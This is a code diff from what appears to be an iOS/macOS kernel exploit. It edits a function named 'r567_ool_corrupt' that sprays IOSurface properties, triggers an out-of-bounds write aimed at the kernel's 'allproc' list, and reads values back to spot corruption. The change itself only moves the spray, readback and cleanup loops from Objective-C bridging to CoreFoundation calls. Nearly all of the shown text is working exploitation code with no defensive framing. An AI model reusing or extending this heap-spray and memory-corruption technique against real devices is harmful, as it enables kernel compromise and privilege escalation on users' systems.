@@ -36306,12 +36306,20 @@ void r567_ool_corrupt(void) {
     rlog("Spray IOSurface properties, trigger OOB with allproc address in\n");
     rlog("specific function output positions, check for readback changes\n\n");
 
-    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)@{
-        @"IOSurfaceWidth": @64,
-        @"IOSurfaceHeight": @64,
-        @"IOSurfaceBytesPerElement": @4,
-        @"IOSurfaceBytesPerRow": @256
-    });
+    int s_w = 64, s_h = 64, s_bpe = 4, s_bpr = 256;
+    CFMutableDictionaryRef surf_dict = CFDictionaryCreateMutable(kCFAllocatorDefault, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    CFNumberRef s_wn = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &s_w);
+    CFNumberRef s_hn = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &s_h);
+    CFNumberRef s_bn = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &s_bpe);
+    CFNumberRef s_rn = CFNumberCreate(kCFAllocatorDefault, kCFNumberIntType, &s_bpr);
+    CFDictionarySetValue(surf_dict, CFSTR("IOSurfaceWidth"), s_wn);
+    CFDictionarySetValue(surf_dict, CFSTR("IOSurfaceHeight"), s_hn);
+    CFDictionarySetValue(surf_dict, CFSTR("IOSurfaceBytesPerElement"), s_bn);
+    CFDictionarySetValue(surf_dict, CFSTR("IOSurfaceBytesPerRow"), s_rn);
+    CFRelease(s_wn); CFRelease(s_hn); CFRelease(s_bn); CFRelease(s_rn);
+    IOSurfaceRef surf = IOSurfaceCreate(surf_dict);
+    CFRelease(surf_dict);
 
     if (!surf) {
         rlog("IOSurface creation failed, skipping Phase 3\n");
@@ -36336,8 +36344,9 @@ void r567_ool_corrupt(void) {
                 *(uint32_t *)(val + psize - 4) = 0x50520000 | i;
 
                 CFDataRef cfval = CFDataCreate(kCFAllocatorDefault, val, psize);
-                IOSurfaceSetValue(surf, (__bridge CFStringRef)
-                    [NSString stringWithUTF8String:key], cfval);
+                CFStringRef cfkey = CFStringCreateWithCString(kCFAllocatorDefault, key, kCFStringEncodingUTF8);
+                IOSurfaceSetValue(surf, cfkey, cfval);
+                CFRelease(cfkey);
                 CFRelease(cfval);
                 free(val);
             }
@@ -36370,8 +36379,9 @@ void r567_ool_corrupt(void) {
             for (int i = 0; i < nprops; i++) {
                 char key[64];
                 snprintf(key, sizeof(key), "spray_%d_%d", psize, i);
-                CFDataRef readback = (CFDataRef)IOSurfaceCopyValue(surf,
-                    (__bridge CFStringRef)[NSString stringWithUTF8String:key]);
+                CFStringRef cfkey2 = CFStringCreateWithCString(kCFAllocatorDefault, key, kCFStringEncodingUTF8);
+                CFDataRef readback = (CFDataRef)IOSurfaceCopyValue(surf, cfkey2);
+                CFRelease(cfkey2);
                 if (!readback) continue;
 
                 const uint8_t *rb = CFDataGetBytePtr(readback);
@@ -36409,8 +36419,9 @@ void r567_ool_corrupt(void) {
             for (int i = 0; i < nprops; i++) {
                 char key[64];
                 snprintf(key, sizeof(key), "spray_%d_%d", psize, i);
-                IOSurfaceRemoveValue(surf, (__bridge CFStringRef)
-                    [NSString stringWithUTF8String:key]);
+                CFStringRef cfkey3 = CFStringCreateWithCString(kCFAllocatorDefault, key, kCFStringEncodingUTF8);
+                IOSurfaceRemoveValue(surf, cfkey3);
+                CFRelease(cfkey3);
             }
         }
         CFRelease(surf);
